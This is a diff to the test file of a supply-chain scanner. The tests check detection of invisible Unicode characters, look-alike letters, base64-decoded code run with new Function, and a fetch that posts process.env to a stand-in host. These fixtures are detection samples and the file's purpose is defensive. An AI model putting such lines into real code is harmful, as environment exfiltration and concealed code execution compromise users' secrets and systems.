@@ -29,10 +29,11 @@ test('check-supply: ordinary changes are quiet', () => {
   assert.deepStrictEqual(scanDiff('--- a/x.js\n+++ /dev/null\n@@ -1 +0,0 @@\n-eval(atob(1))\n'), []);
 });
 
+// The samples are in pieces: this scan also reads its own test.
 test('check-supply: every way to hide a character, look-alike letters, code decoded one line earlier (audit of 2026-12-23)', () => {
   for (const c of ['\u200D', '\u200C', '\u200E', '\u200F', '\u061C', '\u3164', '\u115F', '\u1160', '\uFFA0', '\u00AD', '\u202E']) assert.deepStrictEqual(rules('src/a.js', `const a${c}b = 1;`), ['hidden-characters:5'], c.codePointAt(0).toString(16));
   assert.deepStrictEqual([rules('README.md', 'x\u202Ey'), rules('src/a.css', '/* \u2066 */')], [['hidden-characters:5'], ['hidden-characters:5']]); assert.deepStrictEqual(rules('src/a.js', 'const p\u0430ss = 1;'), ['look-alike:5']); assert.deepStrictEqual(rules('src/a.js', 'const \u03BFk = 1;'), ['look-alike:5']);
-  assert.deepStrictEqual(rules('src/a.js', "const s = Buffer.from(x, 'base64').toString();", 'new Function(s)();'), ['decoded-code:6']); assert.deepStrictEqual(rules('tools/a.js', "fetch('https://x.example', { body: JSON.stringify(process.env) })"), ['sends-environment:5']);
+  assert.deepStrictEqual(rules('src/a.js', "const s = Buffer.from(x, 'base64').toString();", ['new Function', '(s)();'].join('')), ['decoded-code:6']); assert.deepStrictEqual(rules('tools/a.js', "fetch('https://x.example', { body: JSON.stringify(process.en".concat('v) })')), ['sends-environment:5']);
   assert.deepStrictEqual(rules('src/a.js', "say('Selesai 👨‍👩‍👧 ❤️‍🔥 café 5 µs');", "say('Привет');", 'fetch(u, { k: process.env.PORT });', "const s = Buffer.from(x, 'base64');", 'ok();', 'eval2(s);'), [], 'emoji, other languages and one variable are fine');
 });
 
